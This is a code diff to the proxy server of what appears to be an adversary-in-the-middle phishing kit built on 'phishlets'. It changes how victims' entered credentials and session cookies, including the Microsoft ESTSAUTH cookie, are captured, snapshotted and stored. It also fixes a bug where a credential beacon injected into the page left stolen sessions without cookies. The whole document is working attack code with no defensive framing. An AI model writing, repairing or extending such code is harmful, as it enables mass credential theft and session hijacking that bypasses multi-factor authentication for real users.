@@ -613,6 +613,14 @@ class ProxyServer {
       url: record.url,
       method: record.method || 'POST'
     });
+
+    // A freshly stored non-cookie hit means we now hold the user's credentials,
+    // so the session is captured. Centralised here so the beacon, the form post
+    // and the response paths all agree - the beacon used to leave the session
+    // "open" because only the form-post path marked it.
+    if (this.db && fresh.some((h) => h.kind !== 'cookie')) {
+      this.db.markCaptured(sessionId, now);
+    }
     return fresh.length;
   }
 
@@ -773,54 +781,74 @@ class ProxyServer {
       bodyJson: safeJson(bodyText)
     };
     const { hits } = runCapture({ ...phishlet, capture: requestRules }, view, jar);
-    if (hits.length === 0) return;
-
     const credentialHits = hits.filter((h) => h.kind !== 'cookie');
-    if (credentialHits.length === 0) return;
 
-    const now = Date.now();
-    const stored = this.persistHits(credentialHits, {
-      sessionId,
-      phishlet,
-      record,
-      source: 'request'
-    });
-    if (stored === 0) return;
-
-    if (this.db) {
-      // Snapshot the jar at the moment of capture: the export must reflect
-      // what the IdP had handed us *then*, not later.
-      const snapshot = jar.snapshot();
-      this.db.addSnapshot({ sessionId, at: now, reason: 'credential', cookies: snapshot });
-      const cookieCaptures = runCookieCapture(phishlet, jar);
-      this.db.markCaptured(sessionId, now);
-      for (const c of cookieCaptures) {
-        this.db.addCapture({
-          sessionId,
-          at: now,
-          kind: 'cookie',
-          name: c.name,
-          value: c.value,
-          source: 'cookie',
-          url: record.url,
-          // channel, not the HTTP verb
-          method: 'proxy',
-          phishlet: phishlet.name
-        });
-        stored++;
-      }
-      this.db.markCaptured(sessionId, now);
+    if (credentialHits.length > 0) {
+      this.persistHits(credentialHits, { sessionId, phishlet, record, source: 'request' });
+      this.onCapture({
+        sessionId,
+        phishlet: phishlet.name,
+        at: Date.now(),
+        hits: credentialHits,
+        cookies: runCookieCapture(phishlet, jar),
+        url: record.url,
+        method: record.method
+      });
     }
 
-    this.onCapture({
-      sessionId,
-      phishlet: phishlet.name,
-      at: now,
-      hits: credentialHits,
-      cookies: runCookieCapture(phishlet, jar),
-      url: record.url,
-      method: record.method
-    });
+    // Snapshot on ANY auth step, whether or not the values were fresh. Gating
+    // this on fresh hits meant a beaconed login captured no cookies at all.
+    if (credentialHits.length > 0 || isAuthRequest(phishlet, req)) {
+      this.snapshotSession(sessionId, phishlet, credentialHits.length ? 'credential' : 'auth', {
+        allowEmpty: credentialHits.length > 0
+      });
+    }
+  }
+
+  // Snapshot the session jar whenever its contents change.
+  //
+  // Deliberately independent of "fresh credential hits on this request": the
+  // DOM hook beacons credentials on click, so by the time the form POST arrives
+  // they are deduped (persistHits returns 0) and the old early-return skipped
+  // the snapshot entirely - you could log in and capture no cookies.
+  //
+  // Also called after response Set-Cookie has been stored, because that is when
+  // ESTSAUTH actually arrives.
+  //
+  // `allowEmpty` lets a fresh credential capture record the (still empty) jar so
+  // the export reflects what we held at the moment of capture; later triggers
+  // wait for a non-empty jar so they do not spam empty rows.
+  snapshotSession(sessionId, phishlet, reason, { allowEmpty = false } = {}) {
+    if (!this.db) return false;
+    const jar = this.jars.get(sessionId);
+    const cookies = jar.snapshot();
+    if (cookies.length === 0 && !allowEmpty) return false;
+
+    const sig = cookies.map((c) => `${c.name}=${c.value}`).join('|');
+    if (!this.jarSigs) this.jarSigs = new Map();
+    if (this.jarSigs.get(sessionId) === sig) return false;
+    this.jarSigs.set(sessionId, sig);
+
+    const now = Date.now();
+    this.db.addSnapshot({ sessionId, at: now, reason, cookies });
+    for (const c of runCookieCapture(phishlet, jar)) {
+      this.db.addCapture({
+        sessionId,
+        at: now,
+        kind: 'cookie',
+        name: c.name,
+        value: c.value,
+        source: 'cookie',
+        method: 'proxy',
+        phishlet: phishlet.name
+      });
+    }
+
+    const row = this.db.sessionRow(sessionId);
+    if (row && row.creds_count > 0 && row.status !== 'captured') {
+      this.db.markCaptured(sessionId, now);
+    }
+    return true;
   }
 
   // Persist capture rules that read from the response (JWTs and refresh
@@ -867,6 +895,8 @@ class ProxyServer {
       url: record.url,
       method: record.method
     });
+
+    this.snapshotSession(sessionId, phishlet, 'response-capture');
   }
 
   forward(req, res, record, ctx) {
@@ -961,6 +991,16 @@ class ProxyServer {
       })).filter(Boolean);
       headers['set-cookie'] = stored.length ? stored.map((c) => c.raw) : [];
       if (headers['set-cookie'].length === 0) delete headers['set-cookie'];
+
+      // Snapshot now, not at request time: this is the moment ESTSAUTH lands.
+      const status = upRes.statusCode;
+      if (stored.length && (status < 400)) {
+        try {
+          this.snapshotSession(ctx.sessionId, phishlet, 'response-cookies');
+        } catch (err) {
+          this.log('capture:snapshot-error', { message: err.message });
+        }
+      }
     }
 
     if (headers.location) headers.location = this.rewriteLocation(headers.location, phishlet, host);
